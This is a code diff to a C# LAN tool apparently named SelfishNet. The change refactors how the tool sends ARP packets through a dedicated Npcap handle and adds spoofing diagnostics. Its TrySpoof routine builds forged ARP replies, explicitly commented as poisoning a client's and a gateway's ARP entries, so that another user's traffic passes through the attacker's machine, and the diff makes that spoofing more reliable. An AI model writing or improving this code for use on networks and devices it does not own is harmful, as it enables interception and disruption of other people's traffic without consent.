@@ -26,6 +26,14 @@ namespace SelfishNet
 
         private CPcapNet pcapredirect;
 
+        // Keep ARP capture and ARP injection on separate Npcap handles. The capture
+        // loop owns pcaparp; all ARP sends are serialized through pcapsend.
+        private CPcapNet pcapsend;
+        private readonly object arpSendSync = new object();
+        private readonly object spoofDiagnosticSync = new object();
+        private readonly Dictionary<string, DateTime> lastSpoofDiagnosticUtc =
+            new Dictionary<string, DateTime>(StringComparer.OrdinalIgnoreCase);
+
         private Task arpListenerTask;
         private Task discoveryTask;
         private Task redirectorTask;
@@ -103,6 +111,7 @@ namespace SelfishNet
             while (num1 < 6);
             pcaparp = new CPcapNet();
             pcapredirect = new CPcapNet();
+            pcapsend = new CPcapNet();
             //arpListenerThreadTerminated = new EventWaitHandle(false, EventResetMode.AutoReset);
             //redirectorThreadTerminated = new EventWaitHandle(false, EventResetMode.AutoReset);
             //discovererThreadTerminated = new EventWaitHandle(false, EventResetMode.AutoReset);
@@ -120,6 +129,54 @@ namespace SelfishNet
             }
 
             MessageBox.Show(message, "SelfishNet", MessageBoxButtons.OK, MessageBoxIcon.Error);
+        }
+
+        private bool EnsureArpSendHandle()
+        {
+            lock (arpSendSync)
+            {
+                if (pcapsend == null)
+                    pcapsend = new CPcapNet();
+                if (pcapsend.nicHandle != IntPtr.Zero)
+                    return true;
+
+                string error = null;
+                if (!pcapsend.pcapnet_openLive(networkInterface.Id, 65535, 0, 1, error))
+                {
+                    ReportError("Could not open the dedicated ARP send handle on the selected adapter.");
+                    return false;
+                }
+                return true;
+            }
+        }
+
+        private int SendArpPacket(byte[] packet)
+        {
+            lock (arpSendSync)
+            {
+                if (!EnsureArpSendHandle())
+                    return -1;
+                return pcapsend.pcapnet_sendpacket(packet);
+            }
+        }
+
+        private void ReportSpoofDiagnostic(string address, string details, bool failed)
+        {
+            if (errorReporter == null || string.IsNullOrWhiteSpace(address))
+                return;
+
+            DateTime now = DateTime.UtcNow;
+            lock (spoofDiagnosticSync)
+            {
+                DateTime last;
+                if (lastSpoofDiagnosticUtc.TryGetValue(address, out last) &&
+                    now - last < (failed ? TimeSpan.FromSeconds(10) : TimeSpan.FromSeconds(30)))
+                    return;
+                lastSpoofDiagnosticUtc[address] = now;
+            }
+
+            errorReporter("ARP spoof " + (failed ? "send failure" : "send result") +
+                " for " + address + ": " + details);
         }
 
         /// <summary>
@@ -395,17 +452,16 @@ namespace SelfishNet
         public void FindMac(string ip)
         {
             string str = null;
-            if (!(pcaparp.nicHandle == IntPtr.Zero) || pcaparp.pcapnet_openLive(networkInterface.Id, 65535, 0, 1, str))
-            {
-                byte[] addressBytes = tools.getIpAddress(ip).GetAddressBytes();
-                byte[] numArray = broadcastMac;
-                byte[] numArray1 = localMAC;
-                pcaparp.pcapnet_sendpacket(buildArpPacket(numArray, numArray1, 1, numArray1, localIP, numArray, addressBytes));
-            }
-            else
-            {
-                ReportError(string.IsNullOrWhiteSpace(str) ? "Could not open the selected network adapter for ARP discovery." : str);
-            }
+            if (!EnsureArpSendHandle())
+                return;
+
+            byte[] addressBytes = tools.getIpAddress(ip).GetAddressBytes();
+            byte[] numArray = broadcastMac;
+            byte[] numArray1 = localMAC;
+            int result = SendArpPacket(buildArpPacket(
+                numArray, numArray1, 1, numArray1, localIP, numArray, addressBytes));
+            if (result != 0)
+                ReportError("ARP discovery request send failed for " + ip + " (Npcap result " + result + ").");
         }
 
         public void findMacRouter()
@@ -547,6 +603,10 @@ namespace SelfishNet
             {
                 pcapredirect.pcapnet_close();
             }
+            if (pcapsend != null && pcapsend.nicHandle != IntPtr.Zero)
+            {
+                pcapsend.pcapnet_close();
+            }
         }
 
         public void Spoof(IPAddress ip1, IPAddress ip2)
@@ -559,10 +619,18 @@ namespace SelfishNet
         // an IP as enforced when its cached MAC is missing or stale.
         public bool TrySpoof(IPAddress ip1, IPAddress ip2)
         {
-            if (ip1 == null || ip2 == null || pcaparp == null ||
-                pcaparp.nicHandle == IntPtr.Zero || localMAC == null ||
+            string address = ip1 == null ? "<null>" : ip1.ToString();
+            if (ip1 == null || ip2 == null || localMAC == null ||
                 localMAC.Length != 6 || localIP == null || localIP.Length != 4)
+            {
+                ReportSpoofDiagnostic(address, "invalid input or local adapter identity", true);
                 return false;
+            }
+            if (!EnsureArpSendHandle())
+            {
+                ReportSpoofDiagnostic(address, "dedicated ARP send handle could not be opened", true);
+                return false;
+            }
 
             PC client = pcList.getPCFromIP(ip1.GetAddressBytes());
             PC gateway = pcList.getPCFromIP(ip2.GetAddressBytes());
@@ -571,7 +639,14 @@ namespace SelfishNet
                 client.mac == null || gateway.mac == null ||
                 client.mac.Equals(PhysicalAddress.None) ||
                 gateway.mac.Equals(PhysicalAddress.None))
+            {
+                ReportSpoofDiagnostic(address,
+                    "missing client/gateway record or MAC (client=" + (client == null ? "missing" :
+                    client.mac == null ? "MAC missing" : client.mac.ToString()) +
+                    ", gateway=" + (gateway == null ? "missing" :
+                    gateway.mac == null ? "MAC missing" : gateway.mac.ToString()) + ")", true);
                 return false;
+            }
 
             byte[] clientMac = client.mac.GetAddressBytes();
             byte[] gatewayMac = gateway.mac.GetAddressBytes();
@@ -581,25 +656,35 @@ namespace SelfishNet
             try
             {
                 // Poison the client's gateway entry: advertise the gateway IP to the client IP.
-                int clientGateway = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                int clientGateway = SendArpPacket(buildArpPacket(
                     clientMac, localMAC, 2, localMAC, gateway.ip.GetAddressBytes(),
                     clientMac, client.ip.GetAddressBytes()));
                 // Poison the gateway's client entry: advertise the client IP to the gateway IP.
-                int gatewayClient = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                int gatewayClient = SendArpPacket(buildArpPacket(
                     gatewayMac, localMAC, 2, localMAC, client.ip.GetAddressBytes(),
                     gatewayMac, gateway.ip.GetAddressBytes()));
-                int clientLocal = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                int clientLocal = SendArpPacket(buildArpPacket(
                     localMAC, gatewayMac, 2, gatewayMac, gateway.ip.GetAddressBytes(),
                     localMAC, localIP));
-                int gatewayLocal = pcaparp.pcapnet_sendpacket(buildArpPacket(
+                int gatewayLocal = SendArpPacket(buildArpPacket(
                     localMAC, localMAC, 2, clientMac, client.ip.GetAddressBytes(),
                     localMAC, localIP));
 
-                return clientGateway == 0 && gatewayClient == 0 &&
+                bool success = clientGateway == 0 && gatewayClient == 0 &&
                     clientLocal == 0 && gatewayLocal == 0;
+                ReportSpoofDiagnostic(address,
+                    "clientGateway=" + clientGateway +
+                    ", gatewayClient=" + gatewayClient +
+                    ", clientLocal=" + clientLocal +
+                    ", gatewayLocal=" + gatewayLocal +
+                    ", clientMAC=" + client.mac +
+                    ", gatewayMAC=" + gateway.mac,
+                    !success);
+                return success;
             }
-            catch
+            catch (Exception ex)
             {
+                ReportSpoofDiagnostic(address, "exception=" + ex.GetType().Name + ": " + ex.Message, true);
                 return false;
             }
         }
@@ -716,8 +801,8 @@ namespace SelfishNet
             PC pC = pcList.getPCFromIP(ip2.GetAddressBytes());
             if (pCFromIP != null && pC != null)
             {
-                pcaparp.pcapnet_sendpacket(buildArpPacket(pCFromIP.mac.GetAddressBytes(), pC.mac.GetAddressBytes(), 1, pC.mac.GetAddressBytes(), pC.ip.GetAddressBytes(), broadcastMac, pCFromIP.ip.GetAddressBytes()));
-                pcaparp.pcapnet_sendpacket(buildArpPacket(pC.mac.GetAddressBytes(), pCFromIP.mac.GetAddressBytes(), 1, pCFromIP.mac.GetAddressBytes(), pCFromIP.ip.GetAddressBytes(), broadcastMac, pC.ip.GetAddressBytes()));
+                SendArpPacket(buildArpPacket(pCFromIP.mac.GetAddressBytes(), pC.mac.GetAddressBytes(), 1, pC.mac.GetAddressBytes(), pC.ip.GetAddressBytes(), broadcastMac, pCFromIP.ip.GetAddressBytes()));
+                SendArpPacket(buildArpPacket(pC.mac.GetAddressBytes(), pCFromIP.mac.GetAddressBytes(), 1, pCFromIP.mac.GetAddressBytes(), pCFromIP.ip.GetAddressBytes(), broadcastMac, pC.ip.GetAddressBytes()));
             }
         }
 
